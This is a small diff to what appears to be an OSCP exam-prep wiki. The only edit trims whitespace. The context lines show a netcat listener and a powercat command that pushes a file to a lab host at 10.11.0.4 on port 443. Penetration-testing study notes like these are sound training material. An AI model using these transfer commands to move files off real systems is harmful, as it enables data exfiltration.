@@ -136,7 +136,7 @@ Welcome to the oscp wiki!
 
 - Netcat listener 
  
-`sudo nc -lnvp 443 > receiving_powercat.ps1 `\
+`sudo nc -lnvp 443 > receiving_powercat.ps1`\
 `powercat -c 10.11.0.4 -p 443 -i C:\Users\Offsec\powercat.ps1 `
 
 
